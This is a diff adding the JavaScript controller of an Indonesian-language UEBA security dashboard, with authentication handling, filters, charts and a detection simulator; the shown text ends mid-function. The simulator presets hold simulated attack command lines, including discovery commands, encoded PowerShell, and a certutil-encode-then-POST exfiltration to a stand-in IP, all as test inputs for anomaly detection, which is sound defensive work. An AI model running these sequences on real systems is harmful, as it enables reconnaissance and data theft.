@@ -1,0 +1,2748 @@
+/**
+ * UEBA Sentinel · Security Analytics Dashboard Controller (app.js)
+ * Gaya visual: Modern Spacious Light SOC Theme
+ * Fitur lengkap:
+ *  - Pembaruan grafik in-place (chart.update('none')) dengan cache signature data
+ *    agar kursor hover pada titik grafik tidak pernah merestart/memuat ulang grafik.
+ *  - Sumbu X timeline memakai stempel waktu ringkas (MM-DD HH:mm · user_id).
+ *  - Klik irisan grafik Severity memfilter evaluasi secara interaktif + filter chip kontekstual.
+ *  - Flyout Detail Evaluasi Forensik dengan tab Ringkasan / JSON Mentah + Salin JSON + Active row highlight.
+ *  - Multi-Agent Fleet 3-Tingkat (Armada -> Matriks Pengguna -> Konvergensi Baseline).
+ *  - Benchmark Bab 4 lengkap (Overall 47 window, Known A/B/C, Zero-Day Scenario D) & Simulator Ambang Batas.
+ *  - Tombol Uji Telegram, Toast Modern Dark & Modal konfirmasi gelap (tanpa alert/confirm browser).
+ */
+
+const API_HOST = window.location.hostname === "localhost" ? "localhost" : "127.0.0.1";
+const _urlApiParam = new URLSearchParams(window.location.search).get("api");
+const _cfgApiBase = (window.UEBA_CONFIG && window.UEBA_CONFIG.API_BASE ? String(window.UEBA_CONFIG.API_BASE) : "").trim();
+const _storedApiBase = (localStorage.getItem("ueba_api_base") || "").trim();
+const API_BASE = (_urlApiParam || _cfgApiBase || _storedApiBase || `http://${API_HOST}:8000/api/v1`).replace(/\/+$/, "");
+
+const FEATURE_META = [
+  { key: "total_events", label: "total_events", step: "1", def: 8 },
+  { key: "logon_count", label: "logon_count", step: "1", def: 4 },
+  { key: "privileged_logon_count", label: "privileged_logon_count", step: "1", def: 0 },
+  { key: "failed_count", label: "failed_count", step: "1", def: 0 },
+  { key: "off_hours_events", label: "off_hours_events", step: "1", def: 0 },
+  { key: "is_weekend", label: "is_weekend (0/1)", step: "1", def: 0 },
+  { key: "avg_hour", label: "avg_hour", step: "0.01", def: 9.0 },
+  { key: "unique_targets", label: "unique_targets", step: "1", def: 4 },
+  { key: "unique_processes", label: "unique_processes", step: "1", def: 6 },
+  { key: "process_diversity", label: "process_diversity [AUTO]", step: "0.0001", def: 0.75, readonly: true },
+  { key: "admin_action_count", label: "admin_action_count", step: "1", def: 1 },
+  { key: "doc_action_count", label: "doc_action_count", step: "1", def: 1 },
+  { key: "calc_count", label: "calc_count", step: "1", def: 0 },
+  { key: "creative_count", label: "creative_count", step: "1", def: 2 },
+  { key: "admin_ratio", label: "admin_ratio [AUTO]", step: "0.0001", def: 0.125, readonly: true },
+  { key: "doc_ratio", label: "doc_ratio [AUTO]", step: "0.0001", def: 0.125, readonly: true },
+];
+
+const USER_BASELINES = {
+  user_01: {
+    user_id: "user_01",
+    profile_baseline: "General_Staff",
+    desc: "Pengolahan dokumen SOP/laporan (notepad.exe, msedge.exe), kalkulator (calc.exe), dan aplikasi grafis ringan (mspaint.exe).",
+    ranges: "Rentang Wajar: total_events=6–14 | priv_logon=0 | failed=0 | admin_act=0–1 | doc_act=1",
+    cmdline: 'notepad.exe "C:\\Users\\user_01\\Documents\\SOP_Operasional.txt" | mspaint.exe "C:\\Users\\user_01\\Pictures\\banner_draft.png" | calc.exe',
+    rules: ["60118 (Logon Success 4624)", "92004 (Sysmon Process Spawn)"],
+    features: {
+      total_events: 6, logon_count: 3, privileged_logon_count: 0, failed_count: 0,
+      off_hours_events: 0, is_weekend: 0, avg_hour: 15.0, unique_targets: 3,
+      unique_processes: 5, process_diversity: 0.8333, admin_action_count: 1,
+      doc_action_count: 1, calc_count: 1, creative_count: 0, admin_ratio: 0.1667, doc_ratio: 0.1667
+    }
+  },
+  user_02: {
+    user_id: "user_02",
+    profile_baseline: "General_Staff",
+    desc: "Aktivitas administrasi dokumen (.xlsx, .pdf, .txt), kalkulasi finansial (calc.exe), dan akses portal internal (msedge.exe).",
+    ranges: "Rentang Wajar: total_events=7–15 | priv_logon=0 | failed=0 | admin_act=0–1 | doc_act=1",
+    cmdline: 'notepad.exe "C:\\Users\\user_02\\Documents\\Laporan_Bulanan.txt" | calc.exe | msedge.exe https://intranet.corp.local/portal',
+    rules: ["60118 (Logon Success 4624)", "92004 (Sysmon Process Spawn)"],
+    features: {
+      total_events: 8, logon_count: 4, privileged_logon_count: 0, failed_count: 0,
+      off_hours_events: 0, is_weekend: 0, avg_hour: 9.0, unique_targets: 4,
+      unique_processes: 6, process_diversity: 0.75, admin_action_count: 1,
+      doc_action_count: 1, calc_count: 0, creative_count: 2, admin_ratio: 0.125, doc_ratio: 0.125
+    }
+  },
+  user_03: {
+    user_id: "user_03",
+    profile_baseline: "Privileged_Staff",
+    desc: "Akun IT Administrator yang sah melakukan login hak istimewa (EID 4672) serta menjalankan utilitas diagnostik (tasklist.exe, ping.exe, mmc.exe).",
+    ranges: "Rentang Wajar: total_events=8–18 | priv_logon=1–4 | failed=0 | admin_act=1–3 (median=2)",
+    cmdline: "tasklist.exe /svc | ping.exe -n 4 192.168.10.1 | mmc.exe compmgmt.msc",
+    rules: ["60107 (Special Privileges Assigned 4672)", "92004 (Sysmon Process Spawn)"],
+    features: {
+      total_events: 13, logon_count: 4, privileged_logon_count: 4, failed_count: 0,
+      off_hours_events: 0, is_weekend: 0, avg_hour: 11.0, unique_targets: 4,
+      unique_processes: 6, process_diversity: 0.4615, admin_action_count: 2,
+      doc_action_count: 1, calc_count: 1, creative_count: 0, admin_ratio: 0.1538, doc_ratio: 0.0769
+    }
+  },
+  user_04: {
+    user_id: "user_04",
+    profile_baseline: "General_Staff",
+    desc: "Aktivitas lintas aplikasi perkantoran (dokumen, kalkulator, desain visual, peramban web) dengan pola volume sedang.",
+    ranges: "Rentang Wajar: total_events=6–13 | priv_logon=0 | failed=0 | admin_act=0–1 | doc_act=1",
+    cmdline: 'notepad.exe "C:\\Users\\user_04\\Documents\\Rekap_Harian.txt" | calc.exe | mspaint.exe',
+    rules: ["60118 (Logon Success 4624)", "92004 (Sysmon Process Spawn)"],
+    features: {
+      total_events: 11, logon_count: 4, privileged_logon_count: 0, failed_count: 0,
+      off_hours_events: 0, is_weekend: 0, avg_hour: 9.0, unique_targets: 5,
+      unique_processes: 7, process_diversity: 0.6364, admin_action_count: 1,
+      doc_action_count: 1, calc_count: 1, creative_count: 0, admin_ratio: 0.0909, doc_ratio: 0.0909
+    }
+  },
+  user_05: {
+    user_id: "user_05",
+    profile_baseline: "General_Staff",
+    desc: "Aktivitas rutin perkantoran lintas aplikasi (pengeditan teks, penelusuran web internal, aplikasi grafis) tanpa akses perintah sistem.",
+    ranges: "Rentang Wajar: total_events=5–12 | priv_logon=0 | failed=0 | admin_act=0–1 | doc_act=1",
+    cmdline: 'notepad.exe "C:\\Users\\user_05\\Documents\\Catatan_Rapat.txt" | msedge.exe https://intranet.corp.local',
+    rules: ["60118 (Logon Success 4624)", "92004 (Sysmon Process Spawn)"],
+    features: {
+      total_events: 11, logon_count: 4, privileged_logon_count: 0, failed_count: 0,
+      off_hours_events: 0, is_weekend: 0, avg_hour: 9.0, unique_targets: 4,
+      unique_processes: 6, process_diversity: 0.5455, admin_action_count: 1,
+      doc_action_count: 1, calc_count: 0, creative_count: 1, admin_ratio: 0.0909, doc_ratio: 0.0909
+    }
+  }
+};
+
+const PRESETS = {
+  normal: USER_BASELINES.user_02,
+  normal_priv: USER_BASELINES.user_03,
+  benign_drift: {
+    user_id: "user_03",
+    profile_baseline: "Privileged_Staff",
+    cmdline: 'calc.exe | mspaint.exe "C:\\Users\\user_03\\Pictures\\topologi_jaringan.png" | tasklist.exe /svc',
+    rules: ["60107 (Special Privileges Assigned 4672)", "92004 (Sysmon Process Spawn)"],
+    features: {
+      total_events: 18, logon_count: 2, privileged_logon_count: 2, failed_count: 0,
+      off_hours_events: 0, is_weekend: 0, avg_hour: 14.0, unique_targets: 4,
+      unique_processes: 5, process_diversity: 0.2778, admin_action_count: 2,
+      doc_action_count: 2, calc_count: 5, creative_count: 5, admin_ratio: 0.1111, doc_ratio: 0.1111
+    }
+  },
+  scen_a: {
+    user_id: "user_01",
+    profile_baseline: "General_Staff",
+    cmdline: 'cmd.exe /c whoami /all & net localgroup administrators | powershell.exe -NoP -Command "Get-Acl C:\\Shares\\Restricted | Format-List"',
+    rules: ["67027 (Process Created 4688)", "92036 (Discovery Command)"],
+    features: {
+      total_events: 21, logon_count: 2, privileged_logon_count: 1, failed_count: 0,
+      off_hours_events: 21, is_weekend: 0, avg_hour: 22.15, unique_targets: 4,
+      unique_processes: 8, process_diversity: 0.381, admin_action_count: 6,
+      doc_action_count: 0, calc_count: 0, creative_count: 0, admin_ratio: 0.2857, doc_ratio: 0.0
+    }
+  },
+  scen_b: {
+    user_id: "user_02",
+    profile_baseline: "General_Staff",
+    cmdline: "Audit Object Access Denied (EID 4663) on C:\\Restricted\\Gaji_2026.xlsx | tar.exe -a -cf C:\\Temp\\staging_docs.zip C:\\Users\\user_02\\Documents\\*.pdf",
+    rules: ["60109 (Object Access Denied)", "92039 (Archive Staging Activity)"],
+    features: {
+      total_events: 26, logon_count: 2, privileged_logon_count: 1, failed_count: 3,
+      off_hours_events: 26, is_weekend: 1, avg_hour: 14.5, unique_targets: 5,
+      unique_processes: 7, process_diversity: 0.2692, admin_action_count: 4,
+      doc_action_count: 8, calc_count: 0, creative_count: 0, admin_ratio: 0.1538, doc_ratio: 0.3077
+    }
+  },
+  scen_c: {
+    user_id: "user_04",
+    profile_baseline: "General_Staff",
+    cmdline: "Failed Logon 4625 (x15) -> net.exe use \\\\WIN-SIM-VM01\\IPC$ | powershell.exe -enc UwB0AGEAcgB0AC0AUwBsAGUAZQBwACAALQBzACAANQA=",
+    rules: ["60122 (Logon Failure 4625)", "92032 (Encoded PowerShell)"],
+    features: {
+      total_events: 34, logon_count: 2, privileged_logon_count: 1, failed_count: 15,
+      off_hours_events: 34, is_weekend: 0, avg_hour: 2.3, unique_targets: 6,
+      unique_processes: 9, process_diversity: 0.2647, admin_action_count: 7,
+      doc_action_count: 1, calc_count: 0, creative_count: 0, admin_ratio: 0.2059, doc_ratio: 0.0294
+    }
+  },
+  scen_d: {
+    user_id: "user_05",
+    profile_baseline: "General_Staff",
+    cmdline: "schtasks.exe /query /fo LIST /v | certutil.exe -encode C:\\Temp\\rekap.csv C:\\Temp\\rekap.b64 | powershell.exe Invoke-WebRequest -Uri http://198.51.100.42:8080/upload -Method POST",
+    rules: ["92036 (Scheduled Task Recon)", "92041 (Suspicious Outbound HTTP)"],
+    features: {
+      total_events: 29, logon_count: 2, privileged_logon_count: 1, failed_count: 0,
+      off_hours_events: 29, is_weekend: 0, avg_hour: 23.4, unique_targets: 5,
+      unique_processes: 10, process_diversity: 0.3448, admin_action_count: 9,
+      doc_action_count: 3, calc_count: 0, creative_count: 0, admin_ratio: 0.3103, doc_ratio: 0.1034
+    }
+  }
+};
+
+const VIEW_LABELS = {
+  dashboard: "Dashboard",
+  fleet: "Armada Agent",
+  events: "Riwayat Event",
+  simulator: "Simulator Payload",
+  benchmark: "Benchmark Model"
+};
+
+const VIEW_META = {
+  dashboard: {
+    heading: "Ringkasan Keamanan",
+    subtitle: "Pemantauan skor risiko entitas, evolusi anomali, dan insiden terkini berbasis Hybrid Ensemble.",
+    showFilterBar: true
+  },
+  fleet: {
+    heading: "Armada Multi-Agent",
+    subtitle: "Pilih kartu VM di bawah untuk memeriksa daftar pengguna, kematangan baseline, dan riwayat evaluasinya.",
+    showFilterBar: false
+  },
+  events: {
+    heading: "Riwayat & Verifikasi Event",
+    subtitle: "Telusuri seluruh evaluasi jendela, saring tingkat risiko, dan lakukan verifikasi analis (triage).",
+    showFilterBar: true
+  },
+  simulator: {
+    heading: "Simulator Payload UEBA",
+    subtitle: "Uji respons Isolation Forest, XGBoost, dan Hybrid 5-Gate secara interaktif terhadap baseline pengguna.",
+    showFilterBar: false
+  },
+  benchmark: {
+    heading: "Benchmark & Evaluasi Model",
+    subtitle: "Perbandingan kinerja pada 47 jendela uji unseen serta simulasi sensitivitas ambang batas.",
+    showFilterBar: false
+  }
+};
+
+const SEVERITY_ORDER = ["NORMAL", "NOTICE", "WARNING", "CRITICAL"];
+
+let timelineChartInstance = null;
+let severityChartInstance = null;
+let comparisonChartInstance = null;
+let baselineChartInstance = null;
+
+let currentTimelineItems = [];
+let currentFleetAgents = [];
+let selectedFleetAgentId = null;
+let selectedDeepDiveUser = null;
+let selectedEvalItem = null;
+let selectedEvalId = null;
+let activeModelFilter = "all";
+let pollTimer = null;
+let benchmarkLoaded = false;
+let cachedComparisonOverall = null;
+let perWindowTestPredictions = [];
+let activeTriageQuickFilter = "ALL";
+let fleetSyncInFlight = false;
+let lastWazuhLiveSyncAt = 0;
+const WAZUH_AUTO_SYNC_INTERVAL_MS = 10000;
+
+function resolveTriageStatus(item) {
+  if (!item) return "AUTO_CLEARED";
+  const sev = String(item.severity_level || "NORMAL").toUpperCase();
+  const score = Number(item.ensemble_risk_score ?? item.ensemble_score ?? 0);
+  const isNonNormal = sev !== "NORMAL" || score >= 65.0;
+  const raw = String(item.triage_status || item.alert_triage_status || "").toUpperCase();
+
+  if (raw === "CONFIRMED_TRUE" || raw === "CONFIRMED_COMPROMISE") return "CONFIRMED_TRUE";
+  if (raw === "INVESTIGATING") return "INVESTIGATING";
+  if (raw === "FALSE_POSITIVE") return "FALSE_POSITIVE";
+  if (raw === "BENIGN_ANOMALY") return "BENIGN_ANOMALY";
+  if (raw === "UNREVIEWED" || raw === "OPEN") return "UNREVIEWED";
+
+  // Spesifikasi 5.1: Hanya kategori NORMAL (< 65.0) yang boleh berstatus AUTO_CLEARED.
+  // Kategori NOTICE, WARNING, dan CRITICAL (>= 65.0) wajib berstatus bawaan UNREVIEWED (Belum Diperiksa).
+  return isNonNormal ? "UNREVIEWED" : "AUTO_CLEARED";
+}
+
+function triageBadgeInfo(statusOrItem, maybeItem = null) {
+  const item = (statusOrItem && typeof statusOrItem === "object") ? statusOrItem : maybeItem;
+  const st = item ? resolveTriageStatus(item) : String(statusOrItem || "AUTO_CLEARED").toUpperCase();
+  if (st === "CONFIRMED_TRUE" || st === "CONFIRMED_COMPROMISE") {
+    return { code: "CONFIRMED_TRUE", label: "TERBUKTI BENAR", cls: "sev sev-critical" };
+  }
+  if (st === "INVESTIGATING") {
+    return { code: "INVESTIGATING", label: "DALAM INVESTIGASI", cls: "sev sev-warning" };
+  }
+  if (st === "UNREVIEWED" || st === "OPEN") {
+    return { code: "UNREVIEWED", label: "BELUM DIPERIKSA", cls: "sev sev-notice" };
+  }
+  if (st === "FALSE_POSITIVE") {
+    return { code: "FALSE_POSITIVE", label: "FALSE POSITIVE", cls: "sev border-slate-200 text-slate-600 bg-slate-100" };
+  }
+  if (st === "BENIGN_ANOMALY") {
+    return { code: "BENIGN_ANOMALY", label: "ANOMALI DIKECUALIKAN", cls: "sev border-blue-200 text-blue-700 bg-blue-50" };
+  }
+  return { code: "AUTO_CLEARED", label: "LOLOS OTOMATIS", cls: "sev sev-normal" };
+}
+
+let socJwtToken = sessionStorage.getItem("ueba_soc_jwt") || "";
+let socCurrentUser = null;
+
+function getAuthToken() {
+  return (socJwtToken || sessionStorage.getItem("ueba_soc_jwt") || "").trim();
+}
+
+function authHeaders(extra = {}) {
+  const headers = { ...extra };
+  const tok = getAuthToken();
+  if (tok) {
+    headers["Authorization"] = `Bearer ${tok}`;
+  }
+  return headers;
+}
+
+function showSocLoginOverlay(errMsg = "") {
+  if (pollTimer) {
+    clearInterval(pollTimer);
+    pollTimer = null;
+  }
+  const ov = document.getElementById("soc-auth-overlay");
+  if (ov) ov.classList.remove("hidden");
+  const bar = document.getElementById("auth-session-bar");
+  if (bar) bar.classList.add("hidden");
+  const errEl = document.getElementById("soc-login-error");
+  if (errEl) {
+    if (errMsg) {
+      errEl.textContent = errMsg;
+      errEl.classList.remove("hidden");
+    } else {
+      errEl.classList.add("hidden");
+    }
+  }
+}
+
+function hideSocLoginOverlay(userObj) {
+  socCurrentUser = userObj || socCurrentUser;
+  const ov = document.getElementById("soc-auth-overlay");
+  if (ov) ov.classList.add("hidden");
+  const bar = document.getElementById("auth-session-bar");
+  const pill = document.getElementById("auth-user-pill");
+  const avatar = document.getElementById("auth-avatar");
+  if (bar) bar.classList.remove("hidden");
+  if (pill && socCurrentUser) {
+    pill.textContent = `${socCurrentUser.username} · ${socCurrentUser.role}`;
+  }
+  if (avatar && socCurrentUser) {
+    avatar.textContent = String(socCurrentUser.username || "SA").slice(0, 2).toUpperCase();
+    avatar.title = `${socCurrentUser.display_name || socCurrentUser.username} (${socCurrentUser.role})`;
+  }
+}
+
+async function apiFetch(url, options = {}) {
+  const merged = {
+    ...options,
+    headers: authHeaders(options.headers || {})
+  };
+  const res = await fetch(url, merged);
+  if (res.status === 401 && !url.includes("/auth/login")) {
+    socJwtToken = "";
+    sessionStorage.removeItem("ueba_soc_jwt");
+    showSocLoginOverlay("Sesi login Anda telah berakhir atau dicabut. Silakan masuk kembali.");
+  }
+  return res;
+}
+
+async function restoreSocSession() {
+  const tok = getAuthToken();
+  if (!tok) {
+    showSocLoginOverlay();
+    return false;
+  }
+  try {
+    const res = await fetch(`${API_BASE}/auth/me`, {
+      headers: { Authorization: `Bearer ${tok}` }
+    });
+    if (!res.ok) throw new Error("Sesi tidak valid");
+    const data = await res.json();
+    if (!data.user || data.user.role !== "soc_analyst") {
+      throw new Error("Akun ini bukan peran soc_analyst.");
+    }
+    hideSocLoginOverlay(data.user);
+    return true;
+  } catch {
+    socJwtToken = "";
+    sessionStorage.removeItem("ueba_soc_jwt");
+    showSocLoginOverlay();
+    return false;
+  }
+}
+
+async function handleSocLogout() {
+  const tok = getAuthToken();
+  if (tok) {
+    try {
+      await fetch(`${API_BASE}/auth/logout`, {
+        method: "POST",
+        headers: { Authorization: `Bearer ${tok}` }
+      });
+    } catch {
+      // Abaikan galat jaringan saat logout
+    }
+  }
+  socJwtToken = "";
+  socCurrentUser = null;
+  sessionStorage.removeItem("ueba_soc_jwt");
+  showSocLoginOverlay();
+  showToast("Anda telah keluar dari sesi SOC Dashboard.", "info");
+}
+
+async function downloadAuthenticatedReport(format, dataset) {
+  try {
+    const res = await apiFetch(`${API_BASE}/reports/export?format=${encodeURIComponent(format)}&dataset=${encodeURIComponent(dataset)}`);
+    if (!res.ok) {
+      const errTxt = await res.text();
+      throw new Error(`HTTP ${res.status}: ${errTxt}`);
+    }
+    const blob = await res.blob();
+    const url = URL.createObjectURL(blob);
+    if (format === "html") {
+      window.open(url, "_blank");
+    } else {
+      const a = document.createElement("a");
+      a.href = url;
+      a.download = `ueba_forensic_audit_${dataset}.${format}`;
+      a.click();
+    }
+    setTimeout(() => URL.revokeObjectURL(url), 15000);
+  } catch (e) {
+    showToast(`Gagal mengunduh laporan audit: ${e.message}`, "error");
+  }
+}
+
+// Cache signature untuk mencegah redraw grafik saat polling tidak membawa perubahan
+let lastTimelineSig = "";
+let lastSeveritySig = "";
+
+function sevBadgeClass(statusOrSev) {
+  const v = String(statusOrSev || "").toUpperCase();
+  if (v === "CRITICAL" || v.includes("COMPROMISED")) return "sev sev-critical";
+  if (v === "WARNING" || v === "INVESTIGATING") return "sev sev-warning";
+  if (v === "NOTICE") return "sev sev-notice";
+  return "sev sev-normal";
+}
+
+function escapeHtml(str) {
+  return String(str ?? "")
+    .replace(/&/g, "&amp;")
+    .replace(/</g, "&lt;")
+    .replace(/>/g, "&gt;")
+    .replace(/"/g, "&quot;");
+}
+
+function formatCompactTime(isoStr) {
+  if (!isoStr) return "";
+  const s = String(isoStr).replace("T", " ");
+  // Ambil MM-DD HH:mm dari YYYY-MM-DD HH:mm:ss
+  return s.length >= 16 ? s.slice(5, 16) : s;
+}
+
+// ============================================================================
+// TOAST NOTIFICATION OUI DARK (pengganti alert() browser)
+// ============================================================================
+function showToast(message, type = "info") {
+  const container = document.getElementById("toast-container");
+  if (!container) return;
+  const el = document.createElement("div");
+  const cls =
+    type === "success" ? "toast-success" :
+    type === "warn" ? "toast-warn" :
+    type === "error" ? "toast-error" : "toast-info";
+  el.className = `toast ${cls} pointer-events-auto`;
+  el.textContent = message;
+  container.appendChild(el);
+  setTimeout(() => {
+    el.style.opacity = "0";
+    el.style.transition = "opacity 0.25s ease";
+    setTimeout(() => el.remove(), 260);
+  }, 3600);
+}
+
+// ============================================================================
+// FILTER HELPERS
+// ============================================================================
+function matchesSearchQuery(item, rawQuery) {
+  if (!rawQuery) return true;
+  const q = rawQuery.trim().toLowerCase();
+  if (!q) return true;
+  const fe = item.forensic_evidence || {};
+  const mitre = item.mitre_techniques || [];
+  const hay = [
+    item.evaluation_id,
+    item.user_id,
+    item.profile_baseline,
+    item.host_assigned,
+    item.severity_level,
+    item.detection_source,
+    item.alert_triage_status,
+    mitre.map(m => `${m.technique_id} ${m.name} ${m.tactic}`).join(" "),
+    (fe.triggered_wazuh_rules || []).join(" "),
+    (fe.sample_command_lines || []).join(" "),
+    item.window_start,
+    item.window_end
+  ].join(" ").toLowerCase();
+  return hay.includes(q);
+}
+
+function matchesSeverityFilter(item, sevFilter) {
+  if (!sevFilter || sevFilter === "ALL") return true;
+  if (sevFilter === "ESCALATED") {
+    return item.severity_level === "WARNING" || item.severity_level === "CRITICAL";
+  }
+  return item.severity_level === sevFilter;
+}
+
+function getBaseFilteredItems() {
+  const agentFilter = document.getElementById("filter-agent")?.value || "ALL";
+  const userFilter = document.getElementById("filter-user")?.value || "ALL";
+  const rawQuery = document.getElementById("event-search")?.value || "";
+  return currentTimelineItems.filter(it => {
+    const itAgent = it.agent_id || it.host_assigned || "WIN-SIM-VM01";
+    if (agentFilter !== "ALL" && itAgent !== agentFilter) return false;
+    if (userFilter !== "ALL" && it.user_id !== userFilter) return false;
+    return matchesSearchQuery(it, rawQuery);
+  });
+}
+
+function matchesTriageQuickFilter(item, qFilter) {
+  if (!qFilter || qFilter === "ALL") return true;
+  const info = triageBadgeInfo(item);
+  if (qFilter === "GREY_ZONE") {
+    const sc = Number(item.ensemble_risk_score || 0);
+    return info.code === "AUTO_CLEARED" && sc >= 45.0 && sc < 65.0;
+  }
+  return info.code === qFilter;
+}
+
+function getFilteredItems() {
+  const sevFilter = document.getElementById("forensic-sev-filter")?.value || "ALL";
+  return getBaseFilteredItems().filter(
+    it => matchesSeverityFilter(it, sevFilter) && matchesTriageQuickFilter(it, activeTriageQuickFilter)
+  );
+}
+
+function syncSeverityChip() {
+  const sevFilter = document.getElementById("forensic-sev-filter")?.value || "ALL";
+  const bar = document.getElementById("active-filters-bar");
+  const label = document.getElementById("severity-chip-label");
+  if (!bar || !label) return;
+  if (sevFilter === "ALL") {
+    bar.classList.add("hidden");
+  } else {
+    label.textContent = `Risiko: ${sevFilter}`;
+    bar.classList.remove("hidden");
+  }
+}
+
+// ============================================================================
+// 1. NAVIGASI SIDENAV, HEADER KONTEKSTUAL & FLYOUT (RINGKASAN vs JSON)
+// ============================================================================
+function switchView(viewName) {
+  document.querySelectorAll(".view").forEach(sec => sec.classList.add("hidden"));
+  const target = document.getElementById(`view-${viewName}`);
+  if (target) target.classList.remove("hidden");
+
+  document.querySelectorAll(".nav-link[data-view]").forEach(btn => {
+    btn.classList.toggle("active", btn.getAttribute("data-view") === viewName);
+  });
+  document.querySelectorAll(".tab[data-view]").forEach(btn => {
+    btn.classList.toggle("active", btn.getAttribute("data-view") === viewName);
+  });
+
+  const crumb = document.getElementById("crumb-current");
+  if (crumb) crumb.textContent = VIEW_LABELS[viewName] || "Dashboard";
+
+  const meta = VIEW_META[viewName] || VIEW_META.dashboard;
+  const headingEl = document.getElementById("page-heading");
+  const subtitleEl = document.getElementById("page-subtitle");
+  if (headingEl) headingEl.textContent = meta.heading;
+  if (subtitleEl) subtitleEl.textContent = meta.subtitle;
+
+  const filterBar = document.getElementById("global-filter-bar");
+  if (filterBar) filterBar.classList.toggle("hidden", !meta.showFilterBar);
+
+  if (viewName === "dashboard") {
+    setTimeout(() => {
+      if (timelineChartInstance) timelineChartInstance.resize();
+      if (severityChartInstance) severityChartInstance.resize();
+    }, 30);
+  } else if (viewName === "fleet") {
+    closeFleetAgentDetail();
+    fetchAgentFleet(true, { silent: true });
+  } else if (viewName === "benchmark") {
+    requestAnimationFrame(() => {
+      if (!benchmarkLoaded) {
+        fetchModelsComparison();
+      } else if (cachedComparisonOverall) {
+        renderComparisonChart(cachedComparisonOverall);
+      }
+    });
+  }
+}
+
+function setFlyoutTab(mode) {
+  const tabTable = document.getElementById("flyout-tab-table");
+  const tabJson = document.getElementById("flyout-tab-json");
+  const paneTable = document.getElementById("flyout-pane-table");
+  const paneJson = document.getElementById("flyout-pane-json");
+  const isJson = mode === "json";
+
+  if (tabTable) tabTable.classList.toggle("active", !isJson);
+  if (tabJson) tabJson.classList.toggle("active", isJson);
+  if (paneTable) paneTable.classList.toggle("hidden", isJson);
+  if (paneJson) paneJson.classList.toggle("hidden", !isJson);
+}
+
+function initNavigation() {
+  document.querySelectorAll("[data-view]").forEach(btn => {
+    btn.addEventListener("click", () => switchView(btn.getAttribute("data-view")));
+  });
+
+  const sidenav = document.getElementById("sidenav");
+  const toggleBtn = document.getElementById("btn-toggle-nav");
+  if (toggleBtn && sidenav) {
+    toggleBtn.addEventListener("click", () => {
+      sidenav.classList.toggle("collapsed");
+      setTimeout(() => {
+        if (timelineChartInstance) timelineChartInstance.resize();
+        if (severityChartInstance) severityChartInstance.resize();
+        if (comparisonChartInstance) comparisonChartInstance.resize();
+      }, 180);
+    });
+  }
+
+  const closeFlyoutBtn = document.getElementById("btn-close-flyout");
+  const backdrop = document.getElementById("flyout-backdrop");
+  if (closeFlyoutBtn) closeFlyoutBtn.addEventListener("click", closeFlyout);
+  if (backdrop) backdrop.addEventListener("click", closeFlyout);
+
+  document.getElementById("flyout-tab-table")?.addEventListener("click", () => setFlyoutTab("table"));
+  document.getElementById("flyout-tab-json")?.addEventListener("click", () => setFlyoutTab("json"));
+
+  document.getElementById("btn-copy-json")?.addEventListener("click", async () => {
+    if (!selectedEvalItem) return;
+    try {
+      await navigator.clipboard.writeText(JSON.stringify(selectedEvalItem, null, 2));
+      showToast("JSON dokumen berhasil disalin ke clipboard.", "success");
+    } catch {
+      showToast("Clipboard tidak tersedia pada konteks ini.", "warn");
+    }
+  });
+
+  document.addEventListener("keydown", e => {
+    if (e.key === "Escape") {
+      closeFlyout();
+      closeResetModal();
+    }
+  });
+}
+
+function openFlyout(item) {
+  if (!item) return;
+  selectedEvalItem = item;
+  selectedEvalId = item.evaluation_id;
+  populateFlyout(item);
+  renderForensicsTable();
+
+  const flyout = document.getElementById("flyout");
+  const backdrop = document.getElementById("flyout-backdrop");
+  if (flyout) flyout.classList.add("open");
+  if (backdrop) backdrop.classList.remove("hidden");
+}
+
+function closeFlyout() {
+  const flyout = document.getElementById("flyout");
+  const backdrop = document.getElementById("flyout-backdrop");
+  if (flyout) flyout.classList.remove("open");
+  if (backdrop) backdrop.classList.add("hidden");
+  selectedEvalId = null;
+  renderForensicsTable();
+}
+
+// ============================================================================
+// 2. FORM SIMULATOR 16 FITUR, AUTO-RATIO, & AUTO-SYNTHESIZER CLI
+// ============================================================================
+function recalculateSimulatorRatios() {
+  const tot = Math.max(1, parseFloat(document.getElementById("feat-total_events")?.value || "1"));
+  const uProc = Math.max(0, parseFloat(document.getElementById("feat-unique_processes")?.value || "0"));
+  const admAct = Math.max(0, parseFloat(document.getElementById("feat-admin_action_count")?.value || "0"));
+  const docAct = Math.max(0, parseFloat(document.getElementById("feat-doc_action_count")?.value || "0"));
+
+  const procDiv = Math.min(1.0, uProc / tot).toFixed(4);
+  const admRat = Math.min(1.0, admAct / tot).toFixed(4);
+  const docRat = Math.min(1.0, docAct / tot).toFixed(4);
+
+  const elProc = document.getElementById("feat-process_diversity");
+  const elAdm = document.getElementById("feat-admin_ratio");
+  const elDoc = document.getElementById("feat-doc_ratio");
+  if (elProc) elProc.value = procDiv;
+  if (elAdm) elAdm.value = admRat;
+  if (elDoc) elDoc.value = docRat;
+}
+
+function updateUserBaselineCard(userId) {
+  const b = USER_BASELINES[userId] || USER_BASELINES.user_02;
+  const titleEl = document.getElementById("ubase-title");
+  const descEl = document.getElementById("ubase-desc");
+  const rangeEl = document.getElementById("ubase-ranges");
+  if (titleEl) titleEl.textContent = `Profil Baseline Normal: ${b.user_id} (${b.profile_baseline})`;
+  if (descEl) descEl.textContent = b.desc;
+  if (rangeEl) rangeEl.textContent = b.ranges;
+}
+
+function applyPresetObject(preset, labelText) {
+  if (!preset) return;
+  document.getElementById("inp-user-id").value = preset.user_id;
+  document.getElementById("inp-profile").value = preset.profile_baseline;
+  document.getElementById("inp-cmdline").value = preset.cmdline;
+  const rulesEl = document.getElementById("inp-rules");
+  if (rulesEl) rulesEl.value = (preset.rules || []).join(", ");
+
+  FEATURE_META.forEach(f => {
+    const el = document.getElementById(`feat-${f.key}`);
+    if (el && preset.features[f.key] !== undefined) {
+      el.value = preset.features[f.key];
+    }
+  });
+  recalculateSimulatorRatios();
+  updateUserBaselineCard(preset.user_id);
+  if (labelText) showToast(`Preset "${labelText}" dimuat ke form simulator.`, "info");
+}
+
+function synthesizeCommandLineFromFeatures() {
+  const uid = document.getElementById("inp-user-id")?.value || "user_02";
+  const prof = document.getElementById("inp-profile")?.value || "General_Staff";
+  const failed = parseFloat(document.getElementById("feat-failed_count")?.value || "0");
+  const adminAct = parseFloat(document.getElementById("feat-admin_action_count")?.value || "0");
+  const privLogon = parseFloat(document.getElementById("feat-privileged_logon_count")?.value || "0");
+  const docAct = parseFloat(document.getElementById("feat-doc_action_count")?.value || "0");
+  const offHours = parseFloat(document.getElementById("feat-off_hours_events")?.value || "0");
+
+  const cmds = [];
+  const rules = [];
+
